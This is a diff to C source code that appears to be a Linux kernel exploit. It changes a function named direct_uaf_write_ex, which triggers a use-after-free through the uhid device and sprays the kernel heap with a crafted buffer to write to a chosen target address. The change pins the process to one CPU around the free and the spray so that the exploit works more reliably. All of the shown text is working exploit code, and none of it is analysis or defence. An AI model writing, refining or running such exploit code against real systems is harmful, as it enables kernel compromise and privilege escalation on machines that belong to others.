@@ -963,6 +963,8 @@ static int direct_uaf_write_ex(unsigned long long target, long spray_n,
     unsigned char *spray_buf = malloc(SPRAY_LEN);
     int fd_t = -1, fd_p = -1;
     int rc = -1;
+    cpu_set_t saved_aff, one_aff;
+    int pinned = 0;
 
     if (!spray_buf)
         return -1;
@@ -981,9 +983,34 @@ static int direct_uaf_write_ex(unsigned long long target, long spray_n,
         pump_until_start(fd_t, t0 + 1500);
         pump_until_start(fd_p, t0 + 1500);
     }
-    uhid_destroy(fd_t);
     build_direct_uaf(spray_buf, SPRAY_LEN, target, syn_zero);
     spray_drain();
+    if (sched_getaffinity(0, sizeof(saved_aff), &saved_aff) < 0) {
+        perror("sched_getaffinity");
+        goto out;
+    }
+    {
+        int cpu = sched_getcpu();
+
+        if (cpu < 0 || cpu >= CPU_SETSIZE ||
+            !CPU_ISSET(cpu, &saved_aff)) {
+            for (cpu = 0; cpu < CPU_SETSIZE; cpu++)
+                if (CPU_ISSET(cpu, &saved_aff))
+                    break;
+        }
+        if (cpu >= CPU_SETSIZE) {
+            fprintf(stderr, "[-] direct_uaf: empty CPU affinity mask\n");
+            goto out;
+        }
+        CPU_ZERO(&one_aff);
+        CPU_SET(cpu, &one_aff);
+        if (sched_setaffinity(0, sizeof(one_aff), &one_aff) != 0) {
+            perror("sched_setaffinity");
+            goto out;
+        }
+        pinned = 1;
+    }
+    uhid_destroy(fd_t);
     if (spray_spread(spray_n, spread_ms, spray_buf) < 0)
         goto out;
     {
@@ -993,9 +1020,13 @@ static int direct_uaf_write_ex(unsigned long long target, long spray_n,
             goto out;
         g_uaf_trigger_ts_ms = now_ms();
     }
+    (void)sched_setaffinity(0, sizeof(saved_aff), &saved_aff);
+    pinned = 0;
     usleep(150000);
     rc = 0;
 out:
+    if (pinned)
+        (void)sched_setaffinity(0, sizeof(saved_aff), &saved_aff);
     if (fd_p >= 0) {
         uhid_destroy(fd_p);
         close(fd_p);
